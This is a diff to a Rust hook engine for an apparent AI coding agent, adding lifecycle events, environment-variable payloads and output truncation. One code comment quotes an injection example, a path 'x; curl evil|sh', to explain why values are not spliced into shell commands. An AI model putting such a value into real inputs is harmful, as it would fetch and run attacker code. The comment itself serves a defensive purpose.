@@ -7,6 +7,13 @@ use serde::{Deserialize, Serialize};
 
 use crate::shell::{default_shell, shell_command_builder};
 
+/// Maximum size in bytes of any single hook payload passed through the child
+/// environment (and of injected `user_prompt_submit` stdout). Larger values
+/// are truncated on a UTF-8 boundary and marked.
+pub const MAX_HOOK_TEXT_BYTES: usize = 64 * 1024;
+
+const TRUNCATION_MARKER: &str = "\n...[truncated]";
+
 /// Hook system configuration
 #[derive(Debug, Clone, Deserialize, Serialize, Default)]
 pub struct HooksConfig {
@@ -15,7 +22,21 @@ pub struct HooksConfig {
     #[serde(default)]
     pub post_tool_use: Vec<HookDef>,
     #[serde(default)]
+    pub post_tool_use_failure: Vec<HookDef>,
+    #[serde(default)]
     pub stop: Vec<HookDef>,
+    #[serde(default)]
+    pub session_start: Vec<HookDef>,
+    #[serde(default)]
+    pub user_prompt_submit: Vec<HookDef>,
+    #[serde(default)]
+    pub pre_compact: Vec<HookDef>,
+    #[serde(default)]
+    pub subagent_start: Vec<HookDef>,
+    #[serde(default)]
+    pub subagent_stop: Vec<HookDef>,
+    #[serde(default)]
+    pub permission_request: Vec<HookDef>,
 }
 
 /// A single hook definition
@@ -23,12 +44,19 @@ pub struct HooksConfig {
 pub struct HookDef {
     pub name: String,
     /// Tool name patterns to match (glob). Empty = match all.
+    /// Only meaningful for tool events.
     #[serde(default)]
     pub tool_match: Vec<String>,
     /// File path patterns to match (glob). Empty = match all.
+    /// Only meaningful for tool events.
     #[serde(default)]
     pub file_match: Vec<String>,
-    /// Shell command to execute. Tool input is exposed as environment
+    /// Optional glob filter matched against the event's subject (see
+    /// [`HookEvent::subject`]). Multiple alternatives may be separated with
+    /// `|` or `,`, e.g. `"startup|resume"`. Empty/absent = match all.
+    #[serde(default)]
+    pub matcher: Option<String>,
+    /// Shell command to execute. Event payloads are exposed as environment
     /// variables (`TOOL_INPUT`, `TOOL_INPUT_FILE_PATH`, ...), never spliced
     /// into this text; reference them with the shell's own syntax
     /// (`$TOOL_INPUT_FILE_PATH` on POSIX shells, `%TOOL_INPUT_FILE_PATH%` on
@@ -41,6 +69,231 @@ pub struct HookDef {
 
 fn default_hook_timeout() -> u64 {
     30_000
+}
+
+/// Lifecycle events that can trigger hooks.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum HookEvent {
+    PreToolUse,
+    PostToolUse,
+    PostToolUseFailure,
+    Stop,
+    SessionStart,
+    UserPromptSubmit,
+    PreCompact,
+    SubagentStart,
+    SubagentStop,
+    PermissionRequest,
+}
+
+impl HookEvent {
+    pub const ALL: [HookEvent; 10] = [
+        HookEvent::PreToolUse,
+        HookEvent::PostToolUse,
+        HookEvent::PostToolUseFailure,
+        HookEvent::Stop,
+        HookEvent::SessionStart,
+        HookEvent::UserPromptSubmit,
+        HookEvent::PreCompact,
+        HookEvent::SubagentStart,
+        HookEvent::SubagentStop,
+        HookEvent::PermissionRequest,
+    ];
+
+    /// Snake-case event name, also passed as the `HOOK_EVENT` env variable.
+    pub fn as_str(self) -> &'static str {
+        match self {
+            Self::PreToolUse => "pre_tool_use",
+            Self::PostToolUse => "post_tool_use",
+            Self::PostToolUseFailure => "post_tool_use_failure",
+            Self::Stop => "stop",
+            Self::SessionStart => "session_start",
+            Self::UserPromptSubmit => "user_prompt_submit",
+            Self::PreCompact => "pre_compact",
+            Self::SubagentStart => "subagent_start",
+            Self::SubagentStop => "subagent_stop",
+            Self::PermissionRequest => "permission_request",
+        }
+    }
+
+    /// Whether a rejecting hook aborts the operation (non-zero exit or
+    /// timeout/execution failure). Non-blocking events only collect output.
+    pub fn is_blocking(self) -> bool {
+        matches!(
+            self,
+            Self::PreToolUse | Self::UserPromptSubmit | Self::PermissionRequest
+        )
+    }
+
+    /// Whether `tool_match` / `file_match` filters are meaningful for this event.
+    pub fn uses_tool_matching(self) -> bool {
+        matches!(
+            self,
+            Self::PreToolUse | Self::PostToolUse | Self::PostToolUseFailure | Self::PermissionRequest
+        )
+    }
+
+    /// The subject a `matcher` glob is matched against, if the event has one.
+    pub fn subject(self) -> &'static str {
+        match self {
+            Self::PreToolUse | Self::PostToolUse | Self::PostToolUseFailure | Self::PermissionRequest => "tool name",
+            Self::SessionStart => "session source",
+            Self::PreCompact => "compact trigger",
+            Self::SubagentStart | Self::SubagentStop => "subagent mode",
+            Self::Stop | Self::UserPromptSubmit => "none",
+        }
+    }
+
+    fn hooks(self, config: &HooksConfig) -> &[HookDef] {
+        match self {
+            Self::PreToolUse => &config.pre_tool_use,
+            Self::PostToolUse => &config.post_tool_use,
+            Self::PostToolUseFailure => &config.post_tool_use_failure,
+            Self::Stop => &config.stop,
+            Self::SessionStart => &config.session_start,
+            Self::UserPromptSubmit => &config.user_prompt_submit,
+            Self::PreCompact => &config.pre_compact,
+            Self::SubagentStart => &config.subagent_start,
+            Self::SubagentStop => &config.subagent_stop,
+            Self::PermissionRequest => &config.permission_request,
+        }
+    }
+}
+
+/// Payload for a single hook invocation. Only the fields relevant to the event
+/// are turned into environment variables.
+#[derive(Debug, Clone, Default)]
+pub struct HookContext {
+    pub tool_name: Option<String>,
+    pub tool_input: Option<serde_json::Value>,
+    pub tool_output: Option<String>,
+    pub permission_category: Option<String>,
+    pub session_id: Option<String>,
+    pub session_source: Option<String>,
+    pub user_prompt: Option<String>,
+    pub compact_trigger: Option<String>,
+    pub context_tokens: Option<u64>,
+    pub subagent_id: Option<String>,
+    pub subagent_name: Option<String>,
+    pub subagent_mode: Option<String>,
+    pub subagent_status: Option<String>,
+    pub subagent_turns: Option<usize>,
+}
+
+impl HookContext {
+    pub fn tool(tool_name: &str, tool_input: &serde_json::Value) -> Self {
+        Self {
+            tool_name: Some(tool_name.to_string()),
+            tool_input: Some(tool_input.clone()),
+            ..Self::default()
+        }
+    }
+
+    pub fn with_tool_output(mut self, output: &str) -> Self {
+        self.tool_output = Some(output.to_string());
+        self
+    }
+
+    pub fn with_permission_category(mut self, category: &str) -> Self {
+        self.permission_category = Some(category.to_string());
+        self
+    }
+
+    pub fn with_session_id(mut self, session_id: Option<&str>) -> Self {
+        self.session_id = session_id.map(str::to_string);
+        self
+    }
+
+    pub fn session_start(source: &str, session_id: Option<&str>) -> Self {
+        Self {
+            session_source: Some(source.to_string()),
+            session_id: session_id.map(str::to_string),
+            ..Self::default()
+        }
+    }
+
+    pub fn user_prompt(prompt: &str, session_id: Option<&str>) -> Self {
+        Self {
+            user_prompt: Some(prompt.to_string()),
+            session_id: session_id.map(str::to_string),
+            ..Self::default()
+        }
+    }
+
+    pub fn pre_compact(trigger: &str, context_tokens: u64, session_id: Option<&str>) -> Self {
+        Self {
+            compact_trigger: Some(trigger.to_string()),
+            context_tokens: Some(context_tokens),
+            session_id: session_id.map(str::to_string),
+            ..Self::default()
+        }
+    }
+
+    pub fn subagent_start(id: Option<&str>, name: &str, mode: &str) -> Self {
+        Self {
+            subagent_id: id.map(str::to_string),
+            subagent_name: Some(name.to_string()),
+            subagent_mode: Some(mode.to_string()),
+            ..Self::default()
+        }
+    }
+
+    pub fn subagent_stop(id: Option<&str>, name: &str, mode: &str, status: &str, turns: Option<usize>) -> Self {
+        Self {
+            subagent_id: id.map(str::to_string),
+            subagent_name: Some(name.to_string()),
+            subagent_mode: Some(mode.to_string()),
+            subagent_status: Some(status.to_string()),
+            subagent_turns: turns,
+            ..Self::default()
+        }
+    }
+
+    fn subject(&self, event: HookEvent) -> Option<&str> {
+        match event {
+            HookEvent::PreToolUse
+            | HookEvent::PostToolUse
+            | HookEvent::PostToolUseFailure
+            | HookEvent::PermissionRequest => self.tool_name.as_deref(),
+            HookEvent::SessionStart => self.session_source.as_deref(),
+            HookEvent::PreCompact => self.compact_trigger.as_deref(),
+            HookEvent::SubagentStart | HookEvent::SubagentStop => self.subagent_mode.as_deref(),
+            HookEvent::Stop | HookEvent::UserPromptSubmit => None,
+        }
+    }
+}
+
+/// Output collected from one non-blocking hook invocation.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct HookOutputMessage {
+    pub hook: String,
+    /// Combined stdout/stderr (for non-zero exits) or `error: ...` on failure.
+    pub text: String,
+    /// Raw stdout only; used for `user_prompt_submit` context injection.
+    pub stdout: String,
+}
+
+impl HookOutputMessage {
+    /// Format used by the legacy `post_tool_use` / `stop` APIs:
+    /// `[hook:<name>] <text>`.
+    pub fn formatted(&self) -> String {
+        format!("[hook:{}] {}", self.hook, self.text)
+    }
+}
+
+/// Result of running all matching hooks for one event.
+#[derive(Debug)]
+pub enum HookOutcome {
+    /// Every matching hook succeeded (or the event is non-blocking).
+    Completed { messages: Vec<HookOutputMessage> },
+    /// A hook in a blocking event exited non-zero.
+    Blocked { hook: String, output: String },
+    /// A hook in a blocking event timed out or could not be executed.
+    Failed {
+        hook: String,
+        error: HookError,
+        timed_out: bool,
+    },
 }
 
 /// Event-driven hook engine
@@ -67,26 +320,72 @@ impl HookEngine {
         }
     }
 
-    /// Run pre-tool-use hooks. Returns Err if any hook blocks execution.
-    pub async fn run_pre_tool_use(&self, tool_name: &str, tool_input: &serde_json::Value) -> Result<(), HookError> {
-        let matching: Vec<_> = self
-            .config
-            .pre_tool_use
+    /// Unified entry point: run every hook configured for `event` whose filters
+    /// match `ctx`. Hooks run serially in configuration order.
+    ///
+    /// Blocking events stop at the first non-zero exit (`Blocked`) or
+    /// timeout/execution failure (`Failed`). Non-blocking events collect all
+    /// outputs and never fail the caller.
+    pub async fn run_event(&self, event: HookEvent, ctx: &HookContext) -> HookOutcome {
+        let blocking = event.is_blocking();
+        let subject = ctx.subject(event);
+        let matching: Vec<&HookDef> = event
+            .hooks(&self.config)
             .iter()
-            .filter(|h| matches_tool(h, tool_name, tool_input))
+            .filter(|hook| matches_hook(hook, event, ctx, subject))
             .collect();
 
+        let mut messages = Vec::new();
         for hook in matching {
-            let env = self.build_hook_env(tool_name, tool_input);
-            let result = run_hook_command(&hook.command, &env, hook.timeout_ms, &self.cwd).await?;
-            if !result.success {
-                return Err(HookError::Blocked {
-                    hook_name: hook.name.clone(),
-                    output: result.output,
-                });
+            let env = self.build_env(event, hook, ctx);
+            match run_hook_command(&hook.command, &env, hook.timeout_ms, &self.cwd).await {
+                Ok(result) => {
+                    let text = result.output.trim().to_string();
+                    if !result.success && blocking {
+                        return HookOutcome::Blocked {
+                            hook: hook.name.clone(),
+                            output: result.output,
+                        };
+                    }
+                    if !text.is_empty() {
+                        messages.push(HookOutputMessage {
+                            hook: hook.name.clone(),
+                            text,
+                            stdout: result.stdout.trim().to_string(),
+                        });
+                    }
+                }
+                Err(e) => {
+                    if blocking {
+                        let timed_out = matches!(e, HookError::Timeout { .. });
+                        return HookOutcome::Failed {
+                            hook: hook.name.clone(),
+                            error: e,
+                            timed_out,
+                        };
+                    }
+                    messages.push(HookOutputMessage {
+                        hook: hook.name.clone(),
+                        text: format!("error: {}", e),
+                        stdout: String::new(),
+                    });
+                }
             }
         }
-        Ok(())
+        HookOutcome::Completed { messages }
+    }
+
+    /// Run pre-tool-use hooks. Returns Err if any hook blocks execution.
+    pub async fn run_pre_tool_use(&self, tool_name: &str, tool_input: &serde_json::Value) -> Result<(), HookError> {
+        let ctx = HookContext::tool(tool_name, tool_input);
+        match self.run_event(HookEvent::PreToolUse, &ctx).await {
+            HookOutcome::Completed { .. } => Ok(()),
+            HookOutcome::Blocked { hook, output } => Err(HookError::Blocked {
+                hook_name: hook,
+                output,
+            }),
+            HookOutcome::Failed { error, .. } => Err(error),
+        }
     }
 
     /// Run post-tool-use hooks. Errors are logged but don't block.
@@ -96,67 +395,145 @@ impl HookEngine {
         tool_input: &serde_json::Value,
         tool_output: &str,
     ) -> Vec<String> {
-        let matching: Vec<_> = self
-            .config
-            .post_tool_use
-            .iter()
-            .filter(|h| matches_tool(h, tool_name, tool_input))
-            .collect();
-
-        let mut messages = Vec::new();
-        for hook in matching {
-            let mut env = self.build_hook_env(tool_name, tool_input);
-            env.insert("TOOL_OUTPUT".to_string(), tool_output.to_string());
-
-            match run_hook_command(&hook.command, &env, hook.timeout_ms, &self.cwd).await {
-                Ok(result) => {
-                    if !result.output.is_empty() {
-                        messages.push(format!("[hook:{}] {}", hook.name, result.output.trim()));
-                    }
-                }
-                Err(e) => {
-                    messages.push(format!("[hook:{}] error: {}", hook.name, e));
-                }
-            }
-        }
-        messages
+        let ctx = HookContext::tool(tool_name, tool_input).with_tool_output(tool_output);
+        outcome_messages(self.run_event(HookEvent::PostToolUse, &ctx).await)
     }
 
     /// Run stop hooks when agent session ends.
     pub async fn run_stop(&self) -> Vec<String> {
-        let mut messages = Vec::new();
-        for hook in &self.config.stop {
-            match run_hook_command(&hook.command, &self.runtime_env, hook.timeout_ms, &self.cwd).await {
-                Ok(result) => {
-                    if !result.output.is_empty() {
-                        messages.push(format!("[hook:{}] {}", hook.name, result.output.trim()));
-                    }
-                }
-                Err(e) => {
-                    messages.push(format!("[hook:{}] error: {}", hook.name, e));
-                }
-            }
-        }
-        messages
+        let ctx = HookContext::default();
+        outcome_messages(self.run_event(HookEvent::Stop, &ctx).await)
     }
 
     /// Check if any hooks are configured
     pub fn has_hooks(&self) -> bool {
-        !self.config.pre_tool_use.is_empty() || !self.config.post_tool_use.is_empty() || !self.config.stop.is_empty()
+        HookEvent::ALL.iter().any(|event| !event.hooks(&self.config).is_empty())
+    }
+
+    /// Check if any hooks are configured for a specific event
+    pub fn has_event_hooks(&self, event: HookEvent) -> bool {
+        !event.hooks(&self.config).is_empty()
     }
 
     /// Merge additional hooks into the engine's config, skipping duplicates by name.
     /// Used by SkillTool to register skill-specific hooks at invocation time (idempotent).
     pub fn merge_hooks(&mut self, additional: HooksConfig) {
-        merge_vec(&mut self.config.pre_tool_use, additional.pre_tool_use);
-        merge_vec(&mut self.config.post_tool_use, additional.post_tool_use);
-        merge_vec(&mut self.config.stop, additional.stop);
+        let HooksConfig {
+            pre_tool_use,
+            post_tool_use,
+            post_tool_use_failure,
+            stop,
+            session_start,
+            user_prompt_submit,
+            pre_compact,
+            subagent_start,
+            subagent_stop,
+            permission_request,
+        } = additional;
+        merge_vec(&mut self.config.pre_tool_use, pre_tool_use);
+        merge_vec(&mut self.config.post_tool_use, post_tool_use);
+        merge_vec(&mut self.config.post_tool_use_failure, post_tool_use_failure);
+        merge_vec(&mut self.config.stop, stop);
+        merge_vec(&mut self.config.session_start, session_start);
+        merge_vec(&mut self.config.user_prompt_submit, user_prompt_submit);
+        merge_vec(&mut self.config.pre_compact, pre_compact);
+        merge_vec(&mut self.config.subagent_start, subagent_start);
+        merge_vec(&mut self.config.subagent_stop, subagent_stop);
+        merge_vec(&mut self.config.permission_request, permission_request);
     }
 
-    fn build_hook_env(&self, tool_name: &str, tool_input: &serde_json::Value) -> HashMap<String, String> {
+    fn build_env(&self, event: HookEvent, hook: &HookDef, ctx: &HookContext) -> HashMap<String, String> {
         let mut env = self.runtime_env.clone();
-        env.extend(build_env_vars(tool_name, tool_input));
+        let mut insert = |key: &str, value: &str| {
+            env.insert(key.to_string(), truncate_hook_text(value, MAX_HOOK_TEXT_BYTES));
+        };
+        insert("HOOK_EVENT", event.as_str());
+        insert("HOOK_HOOK_NAME", &hook.name);
+        if let Some(session_id) = ctx.session_id.as_deref() {
+            insert("SESSION_ID", session_id);
+        }
+
+        if event.uses_tool_matching() {
+            if let Some(tool_name) = ctx.tool_name.as_deref() {
+                insert("TOOL_NAME", tool_name);
+            }
+            let input = ctx.tool_input.as_ref().unwrap_or(&serde_json::Value::Null);
+            insert("TOOL_INPUT", &input.to_string());
+            if let Some(fp) = input["file_path"].as_str() {
+                insert("TOOL_INPUT_FILE_PATH", fp);
+            }
+            if let Some(cmd) = input["command"].as_str() {
+                insert("TOOL_INPUT_COMMAND", cmd);
+            }
+            if let Some(pattern) = input["pattern"].as_str() {
+                insert("TOOL_INPUT_PATTERN", pattern);
+            }
+        }
+        match event {
+            HookEvent::PostToolUse | HookEvent::PostToolUseFailure => {
+                if let Some(output) = ctx.tool_output.as_deref() {
+                    insert("TOOL_OUTPUT", output);
+                }
+            }
+            HookEvent::PermissionRequest => {
+                if let Some(category) = ctx.permission_category.as_deref() {
+                    insert("PERMISSION_CATEGORY", category);
+                }
+            }
+            HookEvent::SessionStart => {
+                if let Some(source) = ctx.session_source.as_deref() {
+                    insert("SESSION_SOURCE", source);
+                }
+            }
+            HookEvent::UserPromptSubmit => {
+                if let Some(prompt) = ctx.user_prompt.as_deref() {
+                    insert("USER_PROMPT", prompt);
+                }
+            }
+            HookEvent::PreCompact => {
+                if let Some(trigger) = ctx.compact_trigger.as_deref() {
+                    insert("COMPACT_TRIGGER", trigger);
+                }
+                if let Some(tokens) = ctx.context_tokens {
+                    insert("CONTEXT_TOKENS", &tokens.to_string());
+                }
+            }
+            HookEvent::SubagentStart | HookEvent::SubagentStop => {
+                if let Some(id) = ctx.subagent_id.as_deref() {
+                    insert("SUBAGENT_ID", id);
+                }
+                if let Some(name) = ctx.subagent_name.as_deref() {
+                    insert("SUBAGENT_NAME", name);
+                }
+                if let Some(mode) = ctx.subagent_mode.as_deref() {
+                    insert("SUBAGENT_MODE", mode);
+                }
+                if event == HookEvent::SubagentStop {
+                    if let Some(status) = ctx.subagent_status.as_deref() {
+                        insert("SUBAGENT_STATUS", status);
+                    }
+                    if let Some(turns) = ctx.subagent_turns {
+                        insert("SUBAGENT_TURNS", &turns.to_string());
+                    }
+                }
+            }
+            HookEvent::PreToolUse | HookEvent::Stop => {}
+        }
         env
+    }
+}
+
+fn outcome_messages(outcome: HookOutcome) -> Vec<String> {
+    match outcome {
+        HookOutcome::Completed { messages } => messages.iter().map(HookOutputMessage::formatted).collect(),
+        HookOutcome::Blocked { hook, output } => vec![
+            HookError::Blocked {
+                hook_name: hook,
+                output,
+            }
+            .to_string(),
+        ],
+        HookOutcome::Failed { error, .. } => vec![error.to_string()],
     }
 }
 
@@ -169,24 +546,48 @@ fn merge_vec(existing: &mut Vec<HookDef>, incoming: Vec<HookDef>) {
     }
 }
 
-/// Environment variables available to hook commands
-fn build_env_vars(tool_name: &str, tool_input: &serde_json::Value) -> HashMap<String, String> {
-    let mut env = HashMap::new();
-    env.insert("TOOL_NAME".to_string(), tool_name.to_string());
-    env.insert("TOOL_INPUT".to_string(), tool_input.to_string());
+/// Truncate `text` to at most `max_bytes` bytes on a UTF-8 boundary. Values
+/// over the limit are cut and marked with a trailing `...[truncated]`.
+pub fn truncate_hook_text(text: &str, max_bytes: usize) -> String {
+    if text.len() <= max_bytes {
+        return text.to_string();
+    }
+    let marker = TRUNCATION_MARKER;
+    let budget = max_bytes.saturating_sub(marker.len());
+    let mut end = budget.min(text.len());
+    while end > 0 && !text.is_char_boundary(end) {
+        end -= 1;
+    }
+    format!("{}{}", &text[..end], marker)
+}
 
-    // Extract common fields for convenience
-    if let Some(fp) = tool_input["file_path"].as_str() {
-        env.insert("TOOL_INPUT_FILE_PATH".to_string(), fp.to_string());
+fn matches_hook(hook: &HookDef, event: HookEvent, ctx: &HookContext, subject: Option<&str>) -> bool {
+    if event.uses_tool_matching()
+        && let Some(tool_name) = ctx.tool_name.as_deref()
+        && !matches_tool(
+            hook,
+            tool_name,
+            ctx.tool_input.as_ref().unwrap_or(&serde_json::Value::Null),
+        )
+    {
+        return false;
     }
-    if let Some(cmd) = tool_input["command"].as_str() {
-        env.insert("TOOL_INPUT_COMMAND".to_string(), cmd.to_string());
-    }
-    if let Some(pattern) = tool_input["pattern"].as_str() {
-        env.insert("TOOL_INPUT_PATTERN".to_string(), pattern.to_string());
-    }
+    matches_matcher(hook.matcher.as_deref(), subject)
+}
 
-    env
+fn matches_matcher(matcher: Option<&str>, subject: Option<&str>) -> bool {
+    let Some(matcher) = matcher.map(str::trim).filter(|m| !m.is_empty()) else {
+        return true;
+    };
+    // Events without a subject ignore the matcher (documented).
+    let Some(subject) = subject else {
+        return true;
+    };
+    matcher
+        .split(['|', ','])
+        .map(str::trim)
+        .filter(|alt| !alt.is_empty())
+        .any(|alt| glob_match(alt, subject))
 }
 
 fn matches_tool(hook: &HookDef, tool_name: &str, tool_input: &serde_json::Value) -> bool {
@@ -217,14 +618,17 @@ fn glob_match(pattern: &str, value: &str) -> bool {
     glob::Pattern::new(pattern).map(|p| p.matches(value)).unwrap_or(false)
 }
 
-// No textual interpolation happens here: every variable (tool input and
+// No textual interpolation happens here: every variable (event payload and
 // runtime env alike) is passed through the child's environment, and the shell
 // expands it as data. Substituting values into the command string let a
 // model-controlled path such as `x; curl evil|sh` become shell syntax.
 
 struct HookResult {
     success: bool,
+    /// Combined stdout and stderr.
     output: String,
+    /// Stdout only.
+    stdout: String,
 }
 
 fn combine_output(stdout: &[u8], stderr: &[u8]) -> String {
@@ -269,6 +673,7 @@ async fn run_hook_command(
             Ok(HookResult {
                 success: exit_code == 0,
                 output: combine_output(&result.stdout, &result.stderr),
+                stdout: String::from_utf8_lossy(&result.stdout).to_string(),
             })
         }
         Err(e) => Err(HookError::ExecutionFailed(e.to_string())),
@@ -283,6 +688,41 @@ pub enum HookError {
     ExecutionFailed(String),
     #[error("Hook timed out after {timeout_ms}ms\n{output}")]
     Timeout { timeout_ms: u64, output: String },
+}
+
+/// Append hooks from `other` to every event, keeping existing order (no
+/// deduplication; used for user + trusted project config merging).
+pub(crate) fn append_hooks(target: &mut HooksConfig, other: HooksConfig) {
+    target.pre_tool_use.extend(other.pre_tool_use);
+    target.post_tool_use.extend(other.post_tool_use);
+    target.post_tool_use_failure.extend(other.post_tool_use_failure);
+    target.stop.extend(other.stop);
+    target.session_start.extend(other.session_start);
+    target.user_prompt_submit.extend(other.user_prompt_submit);
+    target.pre_compact.extend(other.pre_compact);
+    target.subagent_start.extend(other.subagent_start);
+    target.subagent_stop.extend(other.subagent_stop);
+    target.permission_request.extend(other.permission_request);
+}
+
+/// Warn once at config load about tool filters that have no effect on
+/// non-tool events.
+pub(crate) fn warn_ignored_filters(config: &HooksConfig) {
+    for event in HookEvent::ALL {
+        if event.uses_tool_matching() {
+            continue;
+        }
+        for hook in event.hooks(config) {
+            if !hook.tool_match.is_empty() || !hook.file_match.is_empty() {
+                tracing::warn!(
+                    target: "aion_config",
+                    event = event.as_str(),
+                    hook = %hook.name,
+                    "tool_match/file_match are ignored for this hook event"
+                );
+            }
+        }
+    }
 }
 
 #[cfg(test)]
